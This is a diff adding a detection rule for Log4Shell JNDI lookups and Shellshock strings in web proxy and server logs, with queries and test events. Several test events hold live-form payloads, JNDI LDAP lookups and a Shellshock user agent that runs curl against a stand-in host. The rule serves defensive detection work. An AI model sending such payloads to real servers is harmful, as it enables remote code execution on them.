@@ -1,0 +1,111 @@
+id: network.web.jndi-or-shellshock-injection
+name: JNDI lookup or Shellshock string in a request
+description: >
+  A request URL or user agent contains a JNDI lookup expression (Log4Shell) or the Shellshock
+  function prefix. Both exploit code that merely logs or passes on a header, so any application
+  behind the proxy can be the target, not only the one addressed.
+severity: high
+status: active
+data_sources: ["aws:alb", "aws:cloudfront", "cloudflare:http", "nginx:access", "apache:access", "fastly:http",
+  "zeek:http", "suricata:eve"]
+query: |
+  _type=(aws:alb aws:cloudfront cloudflare:http nginx:access apache:access fastly:http zeek:http suricata:eve)
+  | eval url = urldecode(coalesce(request_url, ClientRequestURI, request_uri, url, cs_uri_stem, uri, http.url, ecs.url.path))
+  | where match(url, /\$\{jndi:|\$\{(lower|upper|env|sys):|\(\)\s*\{\s*:;\s*\}/i) or match(ecs.user_agent.original, /\$\{jndi:|\$\{(lower|upper|env|sys):|\(\)\s*\{\s*:;\s*\}/i)
+window: 5m
+every: 1m
+group_by: [ecs.source.ip]
+dedup: 1h
+tags: [attack.initial-access, attack.t1190, attack.execution, attack.t1059]
+alert:
+  title: "Injection string from {{ ecs.source.ip }} against {{ ecs.url.domain }}"
+  fields:
+    - {label: "Client", value: "{{ ecs.source.ip }}"}
+    - {label: "Host", value: "{{ ecs.url.domain }}"}
+    - {label: "Path", value: "{{ ecs.url.path }}"}
+    - {label: "Status", value: "{{ ecs.http.response.status_code }}"}
+    - {label: "User agent", value: "{{ ecs.user_agent.original }}"}
+false_positives:
+  - "Scanners."
+  - "Security teams validating that the patch holds."
+investigation:
+  - "Outbound connections from your servers to the client or its callback host:
+    ecs.destination.ip={{ ecs.source.ip }} | stats count() as events by _type, ecs.source.ip,
+    ecs.destination.port"
+  - "Everything the client requested: _type=(aws:alb aws:cloudfront cloudflare:http nginx:access
+    apache:access fastly:http zeek:http suricata:eve) ecs.source.ip={{ ecs.source.ip }} | stats count() as requests by
+    ecs.url.path, ecs.http.request.method, ecs.http.response.status_code | sort -requests"
+  - "The client address in other sources: ecs.source.ip={{ ecs.source.ip }} not _type=(aws:alb
+    aws:cloudfront cloudflare:http nginx:access apache:access fastly:http zeek:http suricata:eve) | stats count() as events
+    by _type, ecs.event.action, ecs.event.outcome"
+references:
+  - "https://logging.apache.org/log4j/2.x/security.html"
+  - "https://attack.mitre.org/techniques/T1190/"
+  - "https://attack.mitre.org/techniques/T1059/"
+author: Trailgrep
+license: Apache-2.0
+tests:
+  - name: "fires on a JNDI string in the user agent"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "aws:cloudfront", "date": "2026-12-20",
+         "time": "10:07:00", "x_edge_location": "DUB2-C1", "sc_bytes": 900, "c_ip": "203.0.113.80",
+         "cs_method": "GET", "cs_host": "d111111abcdef8.cloudfront.net", "cs_uri_stem": "/",
+         "sc_status": 200, "cs_user_agent": "${jndi:ldap://203.0.113.80:1389/a}",
+         "x_edge_result_type": "Miss", "x_host_header": "www.example.com", "cs_protocol": "https",
+         "cs_bytes": 387, "c_port": 25260, "timestamp": "2026-12-20T10:07:00Z",
+         "ecs": {"event": {"action": "GET", "outcome": "success",
+         "provider": "cloudfront.amazonaws.com"}, "source": {"ip": "203.0.113.80", "port": 25260},
+         "user_agent": {"original": "${jndi:ldap://203.0.113.80:1389/a}"},
+         "url": {"domain": "www.example.com", "path": "/"}, "http": {"request": {"method": "GET"},
+         "response": {"status_code": 200}}, "cloud": {"provider": "aws"},
+         "resource": {"name": "d111111abcdef8.cloudfront.net",
+         "type": "AWS::CloudFront::Distribution"}}}
+    expect: {alerts: 1, groups: ["203.0.113.80"]}
+  - name: "fires on a Shellshock user agent"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "nginx:access", "remote_addr": "203.0.113.80",
+         "timestamp": "2026-12-20T10:07:00Z", "request": "GET /cgi-bin/status HTTP/1.1",
+         "request_method": "GET", "request_uri": "/cgi-bin/status", "server_protocol": "HTTP/1.1",
+         "status": 200, "body_bytes_sent": 5120,
+         "http_user_agent": "() { :; }; /bin/bash -c 'curl http://203.0.113.80/x'",
+         "ecs": {"event": {"action": "GET", "outcome": "success", "provider": "nginx"},
+         "source": {"ip": "203.0.113.80"},
+         "user_agent": {"original": "() { :; }; /bin/bash -c 'curl http://203.0.113.80/x'"},
+         "url": {"path": "/cgi-bin/status"}, "http": {"request": {"method": "GET"},
+         "response": {"status_code": 200}}}}
+    expect: {alerts: 1}
+  - name: "quiet for a browser"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "aws:cloudfront", "date": "2026-12-20",
+         "time": "10:07:00", "x_edge_location": "DUB2-C1", "sc_bytes": 900, "c_ip": "198.51.100.24",
+         "cs_method": "GET", "cs_host": "d111111abcdef8.cloudfront.net", "cs_uri_stem": "/",
+         "sc_status": 200,
+         "cs_user_agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+         "x_edge_result_type": "Miss", "x_host_header": "www.example.com", "cs_protocol": "https",
+         "cs_bytes": 387, "c_port": 25260, "timestamp": "2026-12-20T10:07:00Z",
+         "ecs": {"event": {"action": "GET", "outcome": "success",
+         "provider": "cloudfront.amazonaws.com"}, "source": {"ip": "198.51.100.24", "port": 25260},
+         "user_agent": {"original": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"},
+         "url": {"domain": "www.example.com", "path": "/"}, "http": {"request": {"method": "GET"},
+         "response": {"status_code": 200}}, "cloud": {"provider": "aws"},
+         "resource": {"name": "d111111abcdef8.cloudfront.net",
+         "type": "AWS::CloudFront::Distribution"}}}
+    expect: {alerts: 0}
+  - name: "fires on a JNDI string in a Zeek HTTP record"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:08:00Z", "_type": "zeek:http", "ts": 1797761280.0,
+         "uid": "CUM0KZ3MLUfNB0c001", "id.orig_h": "203.0.113.80", "id.orig_p": 40001,
+         "id.resp_h": "10.0.1.25", "id.resp_p": 80, "method": "GET", "host": "shop.example.com",
+         "uri": "/?x=${jndi:ldap://203.0.113.90:1389/a}", "version": "1.1",
+         "user_agent": "${jndi:ldap://203.0.113.90:1389/a}", "status_code": 200, "status_msg": "OK",
+         "ecs": {"event": {"provider": "zeek", "action": "GET", "outcome": "success"},
+         "source": {"ip": "203.0.113.80", "port": 40001}, "destination": {"ip": "10.0.1.25",
+         "port": 80}, "user_agent": {"original": "${jndi:ldap://203.0.113.90:1389/a}"},
+         "url": {"domain": "shop.example.com", "path": "/"}, "http": {"request": {"method": "GET"},
+         "response": {"status_code": 200}}, "resource": {"name": "shop.example.com",
+         "type": "host"}}}
+    expect: {alerts: 1, groups: ["203.0.113.80"]}
